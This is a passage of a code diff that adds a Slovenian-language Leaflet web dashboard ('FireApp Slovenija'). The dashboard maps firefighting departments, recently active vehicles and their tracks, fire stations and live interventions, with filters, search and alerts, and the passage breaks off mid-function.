+.leaflet-control-zoom a:hover{background:#1e293b!important;color:#fff!important}
+.leaflet-popup-content-wrapper,.leaflet-popup-tip{background:rgba(10,15,26,.96)!important;color:var(--txt)!important;
+ border:1px solid var(--line2);box-shadow:var(--shadow)!important;border-radius:12px!important}
+.leaflet-popup-close-button{color:var(--muted)!important}
+.leaflet-tooltip{background:rgba(10,15,26,.95)!important;color:var(--txt)!important;border:1px solid var(--line2)!important;border-radius:8px!important;font-size:11px!important;padding:4px 8px!important}
+.pop{font:12px/1.45 'Inter',system-ui;color:var(--txt);min-width:175px}
+.pop .pt{font-size:13px;font-weight:700;color:#fff;margin-bottom:2px}
+.pop .pm{color:var(--muted);font-size:11px;margin-top:2px}
+.pop .pgrid{display:flex;gap:8px;align-items:center;flex-wrap:wrap;margin-top:6px;padding-top:6px;border-top:1px solid var(--line)}
+.pop .pbtn{margin-top:7px;width:100%;padding:5px 8px;border-radius:7px;border:1px solid rgba(56,189,248,.4);background:rgba(56,189,248,.14);color:#e0f2fe;font-size:11px;font-weight:600;cursor:pointer}
+.pop .pbtn:hover{background:rgba(56,189,248,.25)}
+
+.scroll::-webkit-scrollbar{width:7px}.scroll::-webkit-scrollbar-thumb{background:rgba(148,163,184,.25);border-radius:999px}
+.scroll::-webkit-scrollbar-thumb:hover{background:rgba(148,163,184,.4)}
+
+@media(max-width:1024px){
+  #prog{display:none}
+  #side{width:320px}
+  #detail{width:300px}
+}
+@media(max-width:640px){
+  #side{width:calc(100% - 24px);height:48%;top:auto;bottom:12px}
+  #detail{width:calc(100% - 24px);height:52%;top:auto;bottom:12px}
+  #basemapBar{top:10px;right:10px;flex-wrap:wrap;max-width:calc(100% - 20px)}
+  #legend{display:none}
+  .chip{min-width:70px;padding:5px 8px}
+  .chip .ic,.hide-sm{display:none}
+}
+</style></head><body>
+<div id="top">
+  <div id="brand">
+    <div class="brand-emblem"><svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2c.5 3.5 3 5.5 3 9a3 3 0 1 1-6 0c0-1.6.7-3 1.5-4.2C8.2 8.2 7 10.6 7 13a5 5 0 0 0 10 0c0-4.2-2.5-7.4-5-11z"/></svg></div>
+    FireApp <span class="sub">SLOVENIJA</span>
+  </div>
+  <span class="conn" id="connPill"><span class="c-dot"></span><span id="connTxt">Povezano</span></span>
+  <div class="chips">
+    <div class="chip cy">
+      <div class="ic"><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M3 21h18M5 21V7l7-4 7 4v14M9 21v-6h6v6"/></svg></div>
+      <div class="val"><span class="n" id="s_depts">–</span><span class="l">Društva</span></div>
+    </div>
+    <div class="chip gr clickable" id="chip_units" title="Prikaži aktivne enote">
+      <div class="ic"><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M10 17h4V5H2v12h3m15 0h2v-3.34a4 4 0 0 0-1.17-2.83L19 9h-5v8h1"/><circle cx="7.5" cy="17.5" r="2.5"/><circle cx="17.5" cy="17.5" r="2.5"/></svg></div>
+      <div class="val"><span class="n" id="s_units">–</span><span class="l">Enote ≤ 1h</span></div>
+    </div>
+    <div class="chip">
+      <div class="ic"><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M22 12h-4l-3 9L9 3l-3 9H2"/></svg></div>
+      <div class="val"><span class="n" id="s_active">–</span><span class="l">Aktivna</span></div>
+    </div>
+    <div class="chip acc clickable" id="chip_iv" title="Prikaži intervencije">
+      <div class="ic"><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"/><line x1="12" y1="9" x2="12" y2="13"/><line x1="12" y1="17" x2="12.01" y2="17"/></svg></div>
+      <div class="val"><span class="n" id="s_iv">–</span><span class="l">Intervencije</span></div>
+    </div>
+    <div class="chip clickable" id="chip_trk" title="Prikaži sledi">
+      <div class="ic"><svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polyline points="22 12 18 12 15 21 9 3 6 12 2 12"/></svg></div>
+      <div class="val"><span class="n" id="s_trk">–</span><span class="l">Sledi</span></div>
+    </div>
+  </div>
+  <div id="prog"><div class="bar"><div class="fill" id="pfill"></div></div><div class="t" id="ptxt">začenjam pregled…</div></div>
+  <div class="top-actions">
+    <button class="icon-btn hide-sm" id="btnActive" title="Povečaj na aktivna vozila (≤ 1h)">◎ Aktivne</button>
+    <button class="icon-btn" id="btnFit" title="Centriraj na Slovenijo">⌖ Slovenija</button>
+    <button class="icon-btn hide-sm" id="btnSound" title="Zvočno opozorilo ob novi intervenciji">🔔 Zvok</button>
+    <button class="icon-btn hide-sm" id="btnFs" title="Celozaslonski način">⛶</button>
+    <button class="icon-btn" id="btnSide" title="Skrij/prikaži stransko vrstico">☰ Plošča</button>
+    <div id="clock">--:--:--</div>
+  </div>
+</div>
+
+<div id="wrap">
+  <div id="side">
+    <div class="head">
+      <div class="tabs">
+        <div class="tab on" id="tab_u">Enote <span class="badge" id="b_u">0</span></div>
+        <div class="tab" id="tab_i">Intervencije <span class="badge" id="b_i">0</span></div>
+        <div class="tab" id="tab_h">Zgodovina <span class="badge" id="b_h">0</span></div>
+      </div>
+      <div class="search-wrap">
+        <span class="search-ic"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg></span>
+        <input type="search" id="q" placeholder="Išči društvo, vozilo ali intervencijo… ( / )">
+        <button id="qClear" title="Počisti iskanje">×</button>
+      </div>
+      <div class="filter-row" id="uFilters">
+        <span class="pill on" data-uf="all">Vsa</span>
+        <span class="pill" data-uf="active">Aktivna</span>
+        <span class="pill" data-uf="10m">≤ 10 min</span>
+        <span class="pill" data-uf="1h">≤ 1 ura</span>
+        <span class="pill" data-uf="tracks">S sledmi</span>
+      </div>
+      <div class="filter-row" id="iFilters" style="display:none">
+        <span class="pill on" data-if="all">Vse</span>
+        <span class="pill" data-if="geo">Z lokacijo</span>
+        <span style="margin-left:auto;font-size:10.5px;color:var(--muted);display:flex;align-items:center;gap:5px">
+          <span>Na mapi:</span>
+          <select id="ivAgeSel" style="background:rgba(6,10,17,.75);color:var(--txt);border:1px solid var(--line);border-radius:7px;padding:3px 6px;font-size:10.5px;outline:none;cursor:pointer">
+            <option value="3600" selected>≤ 1 ura</option>
+            <option value="10800">≤ 3 ure</option>
+            <option value="21600">≤ 6 ur</option>
+            <option value="86400">≤ 24 ur</option>
+          </select>
+        </span>
+      </div>
+      <div class="sub-bar">
+        <span id="cnt">0 zadetkov</span>
+        <select id="sortSel" title="Razvrsti">
+          <option value="recent">Najnovejše</option>
+          <option value="name">Ime A–Ž</option>
+          <option value="units">Št. enot</option>
+        </select>
+      </div>
+      <div class="layers-bar">
+        <span class="l-pill on" data-layer="units"><span class="sw" style="background:var(--green)"></span>Enote</span>
+        <span class="l-pill on" data-layer="tracks"><span class="sw" style="background:var(--cyan)"></span>Sledi</span>
+        <span class="l-pill on" data-layer="iv"><span class="sw" style="background:var(--accent)"></span>Intervencije</span>
+        <span class="l-pill on" data-layer="stations"><span class="sw" style="background:#60a5fa"></span>Domovi</span>
+        <span class="l-pill on" data-layer="labels"><span class="sw" style="background:#e2e8f0"></span>Oznake</span>
+      </div>
+    </div>
+    <div id="list" class="scroll"></div>
+  </div>
+
+  <div id="map"></div>
+
+  <div id="detail">
+    <div class="d-head">
+      <div>
+        <div class="d-title" id="dTitle">Podrobnosti</div>
+        <div class="d-sub" id="dSub"></div>
+      </div>
+      <button id="dClose" title="Zapri">×</button>
+    </div>
+    <div class="d-body scroll" id="dBody"></div>
+  </div>
+
+  <div id="toast">
+    <span class="t-dot"></span>
+    <div class="t-txt" id="toastTxt"></div>
+    <button id="toastBtn">Pokaži</button>
+  </div>
+
+  <div id="basemapBar">
+    <button class="bm-btn" data-bm="sat">Satelit</button>
+    <button class="bm-btn" data-bm="topo">Topo</button>
+    <button class="bm-btn on" data-bm="osm">OSM</button>
+  </div>
+
+  <div id="followBanner">
+    <span>Sledenje aktivno</span>
+    <button id="stopFollow">Prekliči</button>
+  </div>
+
+  <div id="legend">
+    <span><b>Legenda:</b></span>
+    <span class="lg"><span class="sw" style="background:var(--green)"></span>≤10 min</span>
+    <span class="lg"><span class="sw" style="background:var(--amber)"></span>≤1 ura</span>
+    <span class="lg"><span class="sw" style="background:var(--accent);box-shadow:0 0 6px var(--accent)"></span>Intervencija</span>
+    <span class="lg"><span class="sw" style="background:#60a5fa"></span>Gasilski dom</span>
+    <span class="lg-sep"></span>
+    <span class="lg-note">Vozila &gt; 1h skrita</span>
+    <span class="lg-sep"></span>
+    <span id="coords">46.1200, 14.9000</span>
+  </div>
+</div>
+
+<script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
+<script>
+const MAX_VEHICLE_AGE = 3600; // 1 hour strict frontend cutoff
+
+const BASEMAPS = {
+  sat: L.layerGroup([
+    L.tileLayer('https://server.arcgisonline.com/ArcGIS/rest/services/World_Imagery/MapServer/tile/{z}/{y}/{x}', {maxZoom:19}),
+    L.tileLayer('https://server.arcgisonline.com/ArcGIS/rest/services/Reference/World_Boundaries_and_Places/MapServer/tile/{z}/{y}/{x}', {maxZoom:19})
+  ]),
+  topo: L.tileLayer('https://{s}.tile.opentopomap.org/{z}/{x}/{y}.png', {maxZoom:17, subdomains:'abc'}),
+  osm: L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png', {maxZoom:19, subdomains:'abc'})
+};
+
+const map = L.map('map', {zoomControl:false, attributionControl:false}).setView([46.12, 14.9], 8);
+L.control.zoom({position:'bottomright'}).addTo(map);
+let activeBM = BASEMAPS.osm.addTo(map);
+
+const cv = L.canvas({padding:0.4});
+const stLayer = L.layerGroup().addTo(map),
+      trLayer = L.layerGroup().addTo(map),
+      unLayer = L.layerGroup().addTo(map),
+      ivLayer = L.layerGroup().addTo(map),
+      histLayer = L.layerGroup().addTo(map);
+
+let ST = null, IVD = [], TAB = 'u', fitted = false, stHash = '', follow = null, selectedKey = null;
+let uFilter = 'all', iFilter = 'all', sortBy = 'recent', ivMapMaxAge = 3600;
+let soundOn = false, seenIvIds = null, toastTimer = null;
+const layersOn = {units:true, tracks:true, iv:true, stations:true, labels:true};
+
+const $ = id => document.getElementById(id);
+function ageFromTe(te){ if(!te) return null; return Math.max(0, Math.floor(Date.now()/1000 - te)); }
+function isFreshVehicle(te){ const a = ageFromTe(te); return a == null || a <= MAX_VEHICLE_AGE; }
+function isActiveIv(it){ const a = ageFromTe(it.te); return a == null || a <= ivMapMaxAge; }
+function isHistoryIv(it){ const a = ageFromTe(it.te); return a != null && a > ivMapMaxAge; }
+function ageCls(a){ if(a==null) return 's'; if(a<=600) return 'g'; if(a<=3600) return 'o'; return 'r'; }
+function ago(a){ if(a==null) return '—'; if(a<60) return a+'s'; if(a<3600) return Math.floor(a/60)+'m'; if(a<86400) return Math.floor(a/3600)+'h'; return Math.floor(a/86400)+'d'; }
+function minAge(d){
+  let m = null;
+  for(const x of d.mk||[]){ const a=ageFromTe(x.te); if(a!=null&&a<=MAX_VEHICLE_AGE&&(m==null||a<m)) m=a; }
+  for(const t of d.tr||[]){ const a=ageFromTe(t.te); if(a!=null&&a<=MAX_VEHICLE_AGE&&(m==null||a<m)) m=a; }
+  return m;
+}
+function esc(s){ return String(s??'').replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c])); }
+const colByAge = {g:'#22c55e', o:'#f59e0b', r:'#94a3b8', s:'#475569'};
+
+function haversineKm(lat1, lon1, lat2, lon2){
+  const R = 6371, dLat = (lat2-lat1)*Math.PI/180, dLon = (lon2-lon1)*Math.PI/180;
+  const a = Math.sin(dLat/2)**2 + Math.cos(lat1*Math.PI/180)*Math.cos(lat2*Math.PI/180)*Math.sin(dLon/2)**2;
+  return R * 2 * Math.atan2(Math.sqrt(a), Math.sqrt(1-a));
+}
+
+function playAlertChime(){
+  if(!soundOn) return;
+  try{
+    const ctx = new (window.AudioContext || window.webkitAudioContext)();
+    const now = ctx.currentTime;
+    [660, 880].forEach((freq, idx) => {
+      const o = ctx.createOscillator(), g = ctx.createGain();
+      o.type = 'sine'; o.frequency.value = freq;
+      g.gain.setValueAtTime(0.001, now + idx*0.14);
+      g.gain.exponentialRampToValueAtTime(0.12, now + idx*0.14 + 0.02);
+      g.gain.exponentialRampToValueAtTime(0.001, now + idx*0.14 + 0.16);
+      o.connect(g); g.connect(ctx.destination);
+      o.start(now + idx*0.14); o.stop(now + idx*0.14 + 0.18);
+    });
+  }catch(e){}
+}
+
+function showToast(it){
+  $('toastTxt').innerHTML = '<b>Nova intervencija: '+esc(it.dept)+'</b>'+esc((it.text||'').slice(0,95));
+  $('toastBtn').onclick = () => {
+    $('toast').classList.remove('show');
+    openIvDetail(it);
+    if(it.lat!=null){ const p=[it.lat, it.lon]; setFollow(p); map.setView(p, 15); }
+  };
+  $('toast').classList.add('show');
+  clearTimeout(toastTimer);
+  toastTimer = setTimeout(() => $('toast').classList.remove('show'), 9000);
+}
+
+function setFollow(coords){
+  follow = coords;
+  $('followBanner').style.display = coords ? 'flex' : 'none';
+}
+$('stopFollow').onclick = () => setFollow(null);
+map.on('dragstart', () => setFollow(null));
+map.on('mousemove', e => { $('coords').textContent = e.latlng.lat.toFixed(4)+', '+e.latlng.lng.toFixed(4); });
+
+function fitSlovenia(){
+  if(!ST){ map.setView([46.12, 14.9], 8); return; }
+  const b = L.latLngBounds([]);
+  for(const d of ST.departments||[]){
+    for(const s of d.st||[]) b.extend([s.lat, s.lon]);
+    for(const m of d.mk||[]){ if(isFreshVehicle(m.te)) b.extend([m.lat, m.lon]); }
+  }
+  for(const it of IVD) if(it.lat!=null) b.extend([it.lat, it.lon]);
+  if(b.isValid()) map.fitBounds(b.pad(0.08));
+  else map.setView([46.12, 14.9], 8);
+}
+
+function fitActiveUnits(){
+  if(!ST) return;
+  const b = L.latLngBounds([]);
+  for(const d of ST.departments||[]){
+    for(const m of d.mk||[]){ if(isFreshVehicle(m.te)) b.extend([m.lat, m.lon]); }
+  }
+  if(b.isValid()) map.fitBounds(b.pad(0.12));
+  else fitSlovenia();
+}
+
+function openDeptDetail(d){
+  if(!d) return;
+  const freshMk = (d.mk||[]).filter(m=>isFreshVehicle(m.te));
+  const freshTr = (d.tr||[]).filter(t=>isFreshVehicle(t.te));
+  const a = minAge(d);
+  $('dTitle').textContent = d.name || '(brez imena)';
+  $('dSub').textContent = 'Društvo · ' + (a==null ? 'trenutno miruje' : 'zadnji signal pred ' + ago(a));
+  let html = '';
+  if(freshMk.length){
+    html += '<div class="d-sec">Aktivna vozila (≤ 1h) · '+freshMk.length+'</div>';
+    for(const m of freshMk){
+      const ma = ageFromTe(m.te), cls = ageCls(ma);
+      html += '<div class="d-card"><div class="dc-top"><span>'+esc(m.title)+'</span><span class="tag '+cls+'">'+ago(ma)+'</span></div>'+
+        '<div class="dc-meta">'+(m.speed!=null?'<span><b>'+esc(m.speed)+'</b> km/h</span>':'')+
+        (m.tt?'<span>'+esc(m.tt)+'</span>':'')+
+        '<span>'+m.lat.toFixed(4)+', '+m.lon.toFixed(4)+'</span></div>'+
+        '<div class="d-actions"><button class="d-btn" onclick="window._followUnit('+m.lat+','+m.lon+')">Sledi vozilu</button>'+
+        '<a class="d-btn sec" target="_blank" href="https://maps.google.com/?q='+m.lat+','+m.lon+'">Google Maps</a></div></div>';
+    }
+  }else{
+    html += '<div class="d-card"><div class="dc-meta">Trenutno ni aktivnih vozil v zadnji uri.</div></div>';
+  }
+  if(freshTr.length){
+    html += '<div class="d-sec">Sledi · '+freshTr.length+'</div>';
+    for(const t of freshTr){
+      const ta = ageFromTe(t.te);
+      html += '<div class="d-card"><div class="dc-top"><span>'+esc(t.title)+'</span><span class="tag '+ageCls(ta)+'">'+ago(ta)+'</span></div></div>';
+    }
+  }
+  if(d.st && d.st.length){
+    const s = d.st[0];
+    html += '<div class="d-sec">Gasilski dom</div><div class="d-card"><div class="dc-top"><span>'+esc(s.title)+'</span></div>'+
+      '<div class="d-actions"><button class="d-btn sec" onclick="window._jumpTo('+s.lat+','+s.lon+',14)">Pokaži dom</button></div></div>';
+  }
+  $('dBody').innerHTML = html;
+  $('detail').classList.add('open');
+}
+
+function openIvDetail(it){
+  if(!it) return;
+  const a = ageFromTe(it.te);
+  $('dTitle').textContent = it.dept || 'Intervencija';
+  $('dSub').textContent = (it.time||'') + (a!=null ? ' · pred '+ago(a) : '');
+  let html = '<div class="d-card"><div class="dc-top"><span class="tag real">INTERVENCIJA V ŽIVO</span><span class="tag '+ageCls(a)+'">'+ago(a)+'</span></div>'+
+    '<div style="font-size:12.5px;color:#f1f5f9;margin-top:4px">'+esc(it.text||'')+'</div>'+
+    (it.naslov ? '<div class="dc-meta" style="margin-top:4px">📍 '+esc(it.naslov)+'</div>' : '');
+  if(it.lat!=null && it.lon!=null){
+    html += '<div class="d-actions"><button class="d-btn" onclick="window._followUnit('+it.lat+','+it.lon+')">Sledi lokaciji</button>'+
+      '<a class="d-btn sec" target="_blank" href="https://maps.google.com/?q='+it.lat+','+it.lon+'">Google Maps</a></div>';
+  }
+  html += '</div>';
+
+  if(it.lat!=null && it.lon!=null && ST){
+    const near = [];
+    for(const d of ST.departments||[]){
+      for(const m of d.mk||[]){
+        if(!isFreshVehicle(m.te)) continue;
+        near.push({m, dept:d.name, dist:haversineKm(it.lat, it.lon, m.lat, m.lon)});
+      }
+    }
+    near.sort((x,y) => x.dist - y.dist);
+    const top = near.slice(0, 5);
+    if(top.length){
+      html += '<div class="d-sec">Najbližje aktivne enote (≤ 1h)</div>';
+      for(const x of top){
+        const ma = ageFromTe(x.m.te);
+        html += '<div class="d-card" style="cursor:pointer" onclick="window._followUnit('+x.m.lat+','+x.m.lon+')">'+
+          '<div class="dc-top"><span>'+esc(x.m.title)+'</span><span class="tag '+ageCls(ma)+'">'+x.dist.toFixed(1)+' km</span></div>'+
+          '<div class="dc-meta"><span>'+esc(x.dept)+'</span><span>pred '+ago(ma)+'</span></div></div>';
+      }
+    }
+  }
+  $('dBody').innerHTML = html;
+  $('detail').classList.add('open');
+}
+
+$('dClose').onclick = () => { $('detail').classList.remove('open'); histLayer.clearLayers(); };
+window._followUnit = (lat, lon) => { setFollow([lat, lon]); map.setView([lat, lon], Math.max(map.getZoom(), 14)); };
+window._jumpTo = (lat, lon, z) => { setFollow(null); map.setView([lat, lon], z||14); };
+
+function renderStations(depts){
+  if(!layersOn.stations){ stLayer.clearLayers(); stHash=''; return; }
+  let sum=0, n=0, items=[];
+  for(const d of depts){
+    for(const s of d.st||[]){ sum += Math.round(s.lat*1000)+Math.round(s.lon*1000); n++; items.push(s); }
+  }
+  const key = n+':'+sum;
+  if(key === stHash) return;
+  stHash = key;
+  stLayer.clearLayers();
+  for(const s of items){
+    L.circleMarker([s.lat, s.lon], {renderer:cv, radius:2.4, color:'#1e3a5f', fillColor:'#60a5fa', fillOpacity:.65, weight:0.5})
+      .bindTooltip(esc(s.title), {direction:'top'}).addTo(stLayer);
+  }
+}
+
+function renderUnits(depts){
+  unLayer.clearLayers(); trLayer.clearLayers();
+  for(const d of depts){
+    if(layersOn.tracks){
+      for(const t of d.tr||[]){
+        if(!t.pts||!t.pts.length || !isFreshVehicle(t.te)) continue;
+        const a = ageFromTe(t.te); const col = (a!=null&&a<=600)?'#22c55e':'#38bdf8';
+        L.polyline(t.pts, {renderer:cv, color:col, weight:7, opacity:.16}).addTo(trLayer);
+        L.polyline(t.pts, {renderer:cv, color:col, weight:3, opacity:.9}).addTo(trLayer);
+        const p = t.pts[t.pts.length-1];
+        L.circleMarker(p, {renderer:cv, radius:5.5, color:'#060a11', weight:1.5, fillColor:col, fillOpacity:1})
+          .bindPopup('<div class="pop"><div class="pt">'+esc(t.title)+'</div><div class="pm">'+esc(d.name)+'</div><div class="pgrid"><span class="tag '+ageCls(a)+'">pred '+ago(a)+'</span><span>Sled</span></div></div>').addTo(trLayer);
+      }
+    }
+    if(layersOn.units){
+      for(const m of d.mk||[]){
+        if(!isFreshVehicle(m.te)) continue;
+        const a = ageFromTe(m.te), cls = ageCls(a);
+        const lbl = layersOn.labels
+          ? '<div class="veh-lbl">'+esc(m.title)+(m.speed!=null?'<span class="sp">'+esc(m.speed)+' km/h</span>':'')+'</div>'
+          : '';
+        const icon = L.divIcon({
+          className:'',
+          html:'<div class="veh-wrap"><div class="veh-pin '+cls+'"><span class="v-dot"></span></div>'+lbl+'</div>',
+          iconSize:[22,22], iconAnchor:[11,11]
+        });
+        const ttHtml = '<div class="tt-card"><div class="tt-h">'+esc(m.title)+'</div><div class="tt-sub">'+esc(d.name)+'</div>'+
+          '<div class="tt-row"><span class="tag '+cls+'">pred '+ago(a)+'</span>'+
+          (m.speed!=null ? '<span><b>'+esc(m.speed)+'</b> km/h</span>' : '')+
+          (m.tt ? '<span class="tt-sub">'+esc(m.tt)+'</span>' : '')+'</div></div>';
+        const popHtml = '<div class="pop"><div class="pt">'+esc(m.title)+'</div><div class="pm">'+esc(d.name)+'</div>'+
+          '<div class="pgrid"><span class="tag '+cls+'">pred '+ago(a)+'</span>'+
+          (m.speed!=null ? '<span><b>'+esc(m.speed)+'</b> km/h</span>' : '')+
+          (m.tt ? '<span class="pm">'+esc(m.tt)+'</span>' : '')+'</div>'+
+          '<button class="pbtn" onclick="window._followUnit('+m.lat+','+m.lon+')">Sledi vozilu</button></div>';
+        L.marker([m.lat, m.lon], {icon})
+          .bindTooltip(ttHtml, {direction:'top', offset:[0,-14], opacity:1})
+          .bindPopup(popHtml)
+          .on('click', () => { setFollow([m.lat, m.lon]); openDeptDetail(d); }).addTo(unLayer);
+      }
+    }
+  }
+}
+
+function renderIv(){
+  ivLayer.clearLayers();
+  if(!layersOn.iv) return;
+  for(const it of IVD){
+    if(!isActiveIv(it)) continue;
+    if(it.lat==null||it.lon==null) continue;
+    const a = ageFromTe(it.te);
+    const lbl = layersOn.labels ? '<div class="iv-lbl">'+esc(it.dept)+'</div>' : '';
+    const icon = L.divIcon({
+      className:'',
+      html:'<div class="iv-wrap"><div class="iv-pin"><span class="ring"></span><span class="core"><svg width="11" height="11" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2c.5 3.5 3 5.5 3 9a3 3 0 1 1-6 0c0-1.6.7-3 1.5-4.2C8.2 8.2 7 10.6 7 13a5 5 0 0 0 10 0c0-4.2-2.5-7.4-5-11z"/></svg></span></div>'+lbl+'</div>',
+      iconSize:[38,38], iconAnchor:[19,19]
+    });
+    const ttHtml = '<div class="tt-card"><div class="tt-h" style="color:#ff8da1">'+esc(it.dept)+'</div>'+
+      '<div class="tt-sub">'+esc(it.time||'')+(a!=null?' · pred '+ago(a):'')+'</div>'+
+      '<div style="margin-top:4px">'+esc((it.text||'').slice(0,120))+'</div>'+
+      (it.naslov?'<div class="tt-sub" style="margin-top:2px">📍 '+esc(it.naslov)+'</div>':'')+'</div>';
+    L.marker([it.lat, it.lon], {icon})
+      .bindTooltip(ttHtml, {direction:'top', offset:[0,-18], opacity:1})
+      .bindPopup('<div class="pop"><div class="pt">'+esc(it.dept)+'</div><div class="pm">'+esc(it.time||'')+'</div><div style="margin-top:5px">'+esc(it.text||'')+'</div>'+(it.naslov?'<div class="pm">'+esc(it.naslov)+'</div>':'')+'<div style="margin-top:6px;color:#ff5c77;font-weight:700">INTERVENCIJA</div></div>')
+      .on('click', () => { setFollow([it.lat, it.lon]); openIvDetail(it); }).addTo(ivLayer);
+  }
+}
+
+function renderMap(){
+  if(!ST) return;
+  const depts = ST.departments||[];
+  renderStations(depts); renderUnits(depts); renderIv();
+  if(!fitted){ fitted = true; fitSlovenia(); }
+  if(follow && map.getZoom()>=12){ map.panTo(follow, {animate:true}); }
+}
+
+function renderList(){
+  if(!ST){ $('list').innerHTML='<div id="empty">Nalagam podatke iz celotne Slovenije…</div>'; return; }
+  const q = ($('q').value||'').trim().toLowerCase();
+  $('qClear').style.display = q ? 'block' : 'none';
+
+  if(TAB === 'u'){
+    let arr = (ST.departments||[]).slice();
+    if(uFilter === 'active') arr = arr.filter(d => (d.mk&&d.mk.some(m=>isFreshVehicle(m.te)))||(d.tr&&d.tr.some(t=>isFreshVehicle(t.te))));
+    else if(uFilter === '10m') arr = arr.filter(d => { const a=minAge(d); return a!=null && a<=600; });
+    else if(uFilter === '1h') arr = arr.filter(d => { const a=minAge(d); return a!=null && a<=3600; });
+    else if(uFilter === 'tracks') arr = arr.filter(d => d.tr && d.tr.some(t=>isFreshVehicle(t.te)));
+
+    if(q){
+      arr = arr.filter(d =>
+        (d.name||'').toLowerCase().includes(q) ||
+        (d.mk||[]).some(m => (m.title||'').toLowerCase().includes(q))
+      );
+    }
+
+    arr.sort((a,b) => {
+      if(sortBy === 'name') return (a.name||'').localeCompare(b.name||'');
+      if(sortBy === 'units') return ((b.mk||[]).length - (a.mk||[]).length) || (a.name||'').localeCompare(b.name||'');
+      const am = minAge(a), bm = minAge(b);
+      return (am==null?1e15:am) - (bm==null?1e15:bm) || (a.name||'').localeCompare(b.name||'');
+    });
+
+    $('cnt').textContent = arr.length + ' društev';
+    if(!arr.length){ $('list').innerHTML='<div id="empty">Ni ustreznih društev za izbrane filtre.</div>'; return; }
+
+    const shown = arr.slice(0, 300);
+    $('list').innerHTML = shown.map(d => {
+      const a = minAge(d), cls = ageCls(a);
+      const freshMk = (d.mk||[]).filter(m=>isFreshVehicle(m.te));
+      const ntr = (d.tr||[]).filter(t=>isFreshVehicle(t.te)).length;
+      const label = a==null ? 'miruje' : ago(a);
+      const sel = selectedKey === ('u:'+d.name) ? ' sel' : '';
+      const vPrev = freshMk.slice(0, 3).map(m => '<span class="vchip">'+esc(m.title)+(m.speed!=null?' · '+m.speed+' km/h':'')+'</span>').join('');
+      return '<div class="row'+sel+'" data-nm="'+esc(d.name)+'"><div class="bar" style="background:'+colByAge[cls]+'"></div>'+
+        '<div class="main"><div class="nm">'+esc(d.name||'(brez imena)')+'</div>'+
+        '<div class="meta"><span class="tag '+cls+'">'+label+'</span>'+
+        (freshMk.length ? '<span>'+freshMk.length+' '+(freshMk.length===1?'enota':(freshMk.length<5?'enote':'enot'))+'</span>' : '')+
+        (ntr ? '<span>'+ntr+' '+(ntr===1?'sled':'sledi')+'</span>' : '')+
+        (d.ok===false ? '<span style="color:#ff7d90">zastarelo</span>' : '')+'</div>'+
+        (vPrev ? '<div class="veh-prev">'+vPrev+'</div>' : '')+'</div></div>';
+    }).join('') + (arr.length>300 ? '<div id="empty">Prikazanih prvih 300 od '+arr.length+' — zožite iskanje</div>' : '');
+
+    $('list').querySelectorAll('.row').forEach(el => {
+      el.onclick = () => {
+        const nm = el.dataset.nm;
+        selectedKey = 'u:'+nm;
+        $('list').querySelectorAll('.row').forEach(r => r.classList.remove('sel'));
+        el.classList.add('sel');
+        const d = (ST.departments||[]).find(x => x.name === nm);
+        if(!d) return;
+        openDeptDetail(d);
+        const freshMk = (d.mk||[]).filter(m=>isFreshVehicle(m.te));
+        if(freshMk.length){ const p=[freshMk[0].lat, freshMk[0].lon]; setFollow(p); map.setView(p, 14); }
+        else if(d.st&&d.st.length){ setFollow(null); map.setView([d.st[0].lat, d.st[0].lon], 13); }
+      };
+    });
+  } else {
+    const isHist = (TAB === 'h');
+    let arr = IVD.filter(it => isHist ? isHistoryIv(it) : isActiveIv(it));
+    if(iFilter === 'geo') arr = arr.filter(it => it.lat!=null && it.lon!=null);
+    if(q){
+      arr = arr.filter(it => ((it.dept||'')+' '+(it.text||'')+' '+(it.naslov||'')).toLowerCase().includes(q));
+    }
+    $('cnt').textContent = arr.length + (isHist ? ' v zgodovini' : ' intervencij');
+    if(!arr.length){
+      $('list').innerHTML='<div id="empty">'+(isHist ? 'Ni starejših intervencij v zgodovini.' : 'Trenutno ni aktivnih intervencij.')+'</div>';
+      return;
+    }
+
+    $('list').innerHTML = arr.map(it => {
+      const a = ageFromTe(it.te);
+      const pin = (it.lat!=null) ? '📍 ' : '';
+      const sel = selectedKey === (TAB+':'+it.id) ? ' sel' : '';
+      const badge = isHist ? '<span class="tag s">ZGODOVINA</span>' : '<span class="tag real">V ŽIVO</span>';
+      const barCol = isHist ? 'var(--amber)' : 'var(--accent)';
+      return '<div class="row'+sel+'" data-iv="'+esc(it.id)+'"><div class="bar" style="background:'+barCol+'"></div>'+
+        '<div class="main"><div class="nm">'+pin+esc(it.dept||'')+' '+badge+'</div>'+
+        '<div class="meta"><span>'+esc(it.time||'')+'</span><span class="tag '+ageCls(a)+'">'+ago(a)+'</span></div>'+
+        '<div style="color:#e2e8f0;font-size:12px;margin-top:3px">'+esc((it.text||'').slice(0,150))+'</div>'+
+        (it.naslov ? '<div style="color:var(--muted);font-size:11px;margin-top:2px">'+esc(it.naslov)+'</div>' : '')+'</div></div>';
+    }).join('');
+
+    $('list').querySelectorAll('.row').forEach(el => {
+      el.onclick = () => {
+        const id = el.dataset.iv;
+        selectedKey = TAB+':'+id;
+        $('list').querySelectorAll('.row').forEach(r => r.classList.remove('sel'));
+        el.classList.add('sel');
+        const it = IVD.find(x => String(x.id) === String(id));
+        if(!it) return;
+        histLayer.clearLayers();
+        openIvDetail(it);
+        if(it.lat!=null){
+          const p=[it.lat, it.lon];
+          if(isHist){
